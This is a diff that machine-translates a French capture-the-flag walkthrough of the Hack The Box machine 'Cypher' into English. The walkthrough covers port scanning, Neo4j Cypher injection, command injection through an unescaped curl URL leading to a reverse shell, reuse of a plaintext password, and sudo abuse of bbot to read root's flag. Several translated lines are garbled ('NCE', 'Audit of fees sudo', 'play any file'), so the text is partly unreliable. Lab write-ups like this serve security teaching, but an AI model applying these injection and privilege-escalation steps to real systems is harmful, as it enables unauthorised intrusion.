@@ -36,23 +36,23 @@ layout:
 * Secure flag extraction and cleanup procedures
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (522).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (523).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.57 -oG allPorts
@@ -60,9 +60,9 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.57 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (524).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.57 -oN targeted
@@ -70,15 +70,15 @@ nmap -sCV -p22,80 10.10.11.57 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (525).png" alt=""><figcaption></figcaption></figure>
 
-On ajoute ensuite l'IP à notre fichier `/etc/hosts` :
+The IP is then added to our `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (526).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Analyse Web - Port 80 (HTTP)
+### Web Analysis - Port 80 (HTTP)
 
 <figure><img src="../../../.gitbook/assets/image (527).png" alt=""><figcaption></figcaption></figure>
 
-On utilise **Gobuster** pour énumérer les répertoires :
+**Gobuster** is used to list directories:
 
 ```bash
 gobuster dir -u http://cypher.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -86,7 +86,7 @@ gobuster dir -u http://cypher.htb/ -w /usr/share/SecLists/Discovery/Web-Content/
 
 <figure><img src="../../../.gitbook/assets/image (529).png" alt=""><figcaption></figcaption></figure>
 
-Dans le répertoire `/testing`, on trouve un fichier `.jar`. On l’extrait :
+The `/testing` directory contains a `.jar` file. We extract:
 
 <figure><img src="../../../.gitbook/assets/image (530).png" alt=""><figcaption></figcaption></figure>
 
@@ -100,7 +100,7 @@ unzip custom-apoc-extension-1.0-SNAPSHOT.jar -d testing
 
 <figure><img src="../../../.gitbook/assets/image (532).png" alt=""><figcaption></figcaption></figure>
 
-On découvre une commande vulnérable :
+We discover a vulnerable command:
 
 ```java
 String[] command = { "/bin/sh", "-c", "curl -s -o /dev/null --connect-timeout 1 -w %{http_code} " + url };
@@ -108,15 +108,15 @@ String[] command = { "/bin/sh", "-c", "curl -s -o /dev/null --connect-timeout 1 
 
 <figure><img src="../../../.gitbook/assets/image (533).png" alt=""><figcaption></figcaption></figure>
 
-**Vulnerability** : l’URL n’est pas échappée, ce qui permet une **injection de commandes shell**.
+**Vulnerability**: URL is not escaped, allowing a ** shell** injection.
 
 ## Injection Neo4j Cypher
 
-Un formulaire de login est vulnérable. Une erreur s’affiche lorsqu’on entre `'`.
+A login form is vulnerable. An error appears when between `'`.
 
 <figure><img src="../../../.gitbook/assets/image (528).png" alt=""><figcaption></figcaption></figure>
 
-On injecte un payload Cypher pour récupérer la version de Neo4j :
+We inject a payload Cypher to recover the version of Neo4j:
 
 {% code overflow="wrap" %}
 ```json
@@ -129,7 +129,7 @@ On injecte un payload Cypher pour récupérer la version de Neo4j :
 
 <figure><img src="../../../.gitbook/assets/image (512).png" alt=""><figcaption></figcaption></figure>
 
-Sur notre serveur, on reçoit la requête :
+On our server, we receive the request:
 
 ```bash
 python3 -m http.server 80
@@ -138,7 +138,7 @@ python3 -m http.server 80
 
 <figure><img src="../../../.gitbook/assets/image (511).png" alt=""><figcaption></figcaption></figure>
 
-### RCE via appel à `custom.getUrlStatusCode()`
+### NCE via call to `custom.getUrlStatusCode()`
 
 <figure><img src="../../../.gitbook/assets/image (513).png" alt=""><figcaption></figcaption></figure>
 
@@ -155,7 +155,7 @@ On place un reverse shell dans `index.html` :
 nc -nlvp 443
 ```
 
-Utilisez l'injection conjointe pour appeler ce **custom.getUrlStatusCode**
+Use the joint injection to call this **custom.getUrlStatusCode**
 
 ```bash
 {
@@ -166,7 +166,7 @@ Utilisez l'injection conjointe pour appeler ce **custom.getUrlStatusCode**
 
 <figure><img src="../../../.gitbook/assets/image (514).png" alt=""><figcaption></figcaption></figure>
 
-#### Amélioration du shell :
+#### Shell Improvement:
 
 ```bash
 script /dev/null -c bash
@@ -181,13 +181,13 @@ stty rows 44 columns 184
 
 ## Pivoting - User Graphasm
 
-Dans `/home/graphasm/`, on trouve un fichier `pwn.py` contenant un mot de passe
+In `/home/graphasm/` there is a `pwn.py` file containing a password
 
 <figure><img src="../../../.gitbook/assets/image (515).png" alt=""><figcaption></figcaption></figure>
 
 * cU4btyib.20xtCMCXkBmerhK
 
-#### Réutilisation de mot de passe
+#### Reuse of password
 
 ### Flag user.txt :)
 
@@ -197,13 +197,13 @@ Dans `/home/graphasm/`, on trouve un fichier `pwn.py` contenant un mot de passe
 
 ### Sudo - bbot (binary)
 
-Vérification des droits sudo :
+Audit of fees sudo:
 
 ```bash
 sudo -l 
 ```
 
-L’utilisateur peut exécuter `/usr/local/bin/bbot` en root.
+The user can run `/usr/local/bin/bbot` in root.
 
 <figure><img src="../../../.gitbook/assets/image (517).png" alt=""><figcaption></figcaption></figure>
 
@@ -224,9 +224,9 @@ if __name__ == '__main__':
 
 ### Exploitation :
 
-Ce script transmet simplement les arguments à la fonction principale de `bbot`. Comme nous pouvons contrôler les arguments fournis, nous pouvons exploiter une fonctionnalité de `bbot` pour lire n’importe quel fichier — y compris ceux qui sont accessibles uniquement par l’utilisateur **root**.
+This script simply transmits arguments to the main function of `bbot`. As we can control the arguments provided, we can use a feature of `bbot` to play any file — including those that are accessible only by user **root**.
 
-Après avoir consulté l’aide ou la documentation d’utilisation de `bbot`, nous avons identifié des options permettant de spécifier un fichier cible ainsi qu’un répertoire de sortie :
+After consulting the help or documentation for using `bbot`, we identified options for specifying a target file and an output directory:
 
 ```bash
 sudo /usr/local/bin/bbot -t /root/root.txt -o /tmp/root -d
@@ -234,11 +234,11 @@ sudo /usr/local/bin/bbot -t /root/root.txt -o /tmp/root -d
 
 **Explication :**
 
-* `-t /root/root.txt` : définit le fichier cible à traiter.
-* `-o /tmp/root` : spécifie le répertoire de sortie (là où les résultats seront stockés).
-* `-d` : active le mode débogage, au cas où des informations supplémentaires seraient nécessaires.
+* `-t /root/root.txt`: sets the target file to be processed.
+* `-o /tmp/root`: specifies the output directory (where the results will be stored).
+* `-d`: Enables debugging mode, in case additional information is needed.
 
-Comme le script s’exécute avec les privilèges **root** et qu’aucune validation des entrées n’est effectuée, cela nous permet de lire des fichiers arbitraires, y compris le fichier final contenant le **flag root**.
+As the script runs with the **root** privileges and no validation of the ns entries is performed, this allows us to play arbitrary files, including the final file containing the **flag root**.
 
 <figure><img src="../../../.gitbook/assets/image (521).png" alt=""><figcaption></figcaption></figure>
 
